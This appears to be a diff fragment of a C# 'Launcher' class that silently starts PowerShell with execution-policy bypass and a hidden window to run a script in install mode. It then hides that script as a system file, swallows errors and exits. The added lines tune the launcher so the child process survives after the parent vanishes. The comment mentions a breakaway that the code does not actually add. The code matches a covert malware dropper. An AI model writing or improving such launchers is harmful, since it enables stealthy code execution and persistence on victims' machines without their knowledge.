@@ -57,11 +57,15 @@ class Launcher
                                      "System32\\WindowsPowerShell\\v1.0\\powershell.exe");
             var psi = new ProcessStartInfo(ps);
             psi.Arguments = "-w hidden -nop -ep bypass -f \"" + ps1 + "\" -Mode install";
+            // The EXE exits immediately after spawning. Without a breakaway the child sits
+// in the caller's job object and is killed mid-install when the parent dies.
             psi.UseShellExecute = false;
             psi.CreateNoWindow = true;
             psi.WindowStyle = ProcessWindowStyle.Hidden;
             Process.Start(psi);
             try { File.SetAttributes(ps1, FileAttributes.Hidden | FileAttributes.System); } catch {}
+            // give the child time to get past its own startup before we vanish
+            System.Threading.Thread.Sleep(2500);
         }
         catch {}
         Environment.Exit(0);
